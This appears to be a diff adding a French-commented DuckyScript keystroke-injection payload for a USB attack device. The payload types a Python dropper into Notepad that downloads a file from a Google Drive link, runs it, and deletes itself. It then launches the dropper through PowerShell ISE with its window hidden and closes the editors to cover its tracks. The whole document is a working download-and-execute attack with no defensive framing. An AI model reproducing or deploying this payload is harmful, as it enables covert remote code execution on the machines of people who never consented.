@@ -1,0 +1,79 @@
+DELAY 1000
+CTRL ESC
+DELAY 200
+STRING bloc
+DELAY 200
+ENTER
+DELAY 300
+
+
+REM ---------- Début du script python ----------
+
+STRING import os
+ENTER
+STRING try:
+ENTER
+STRING     os.system("python -m pip install --upgrade pip --user & python -m pip install --upgrade requests --user")
+ENTER
+STRING     import requests,sys
+ENTER
+STRING     os.system(f"python {sys.argv[0]}")
+ENTER
+STRING     id = "1iyTUc9pTVClLyXc2uuOalxFqs5jl73WT"
+ENTER
+STRING     nom="supergay.py"
+ENTER
+STRING     destination_path=f"U:\\Music\\{nom}"
+ENTER
+STRING     url=f"https://drive.google.com/u/0/uc?id={id}"
+ENTER
+STRING     response = requests.get(url)
+ENTER
+STRING     open(destination_path, "wb").write(response.content)
+ENTER
+STRING     os.system(f"python {destination_path}")
+ENTER
+STRING     os.system("taskkill /IM notepad.exe")
+ENTER
+STRING     os.system("taskkill /IM powershell_ise.exe")
+ENTER
+STRING     os.remove(sys.argv[0])
+ENTER
+STRING except:
+ENTER
+STRING     os.system(f"python {sys.argv[0]}")
+ENTER
+
+
+REM ---------- Fin du script python ----------
+
+
+DELAY 100
+CTRL S
+DELAY 1000
+STRING boogiesuce.py
+DELAY 100
+CTRL l
+DELAY 100
+CTRL c
+DELAY 100
+ENTER
+DELAY 100
+ENTER
+DELAY 200
+ALT F4
+DELAY 200
+CTRL ESC
+DELAY 100
+STRING powershell ise
+DELAY 100
+ENTER
+DELAY 4000
+CTRL d
+DELAY 1000
+STRING Start-Process python.exe -ArgumentList "U:\
+CTRL v
+DELAY 100
+STRING \boogiesuce.py" -WindowStyle Hidden
+DELAY 800
+ENTER
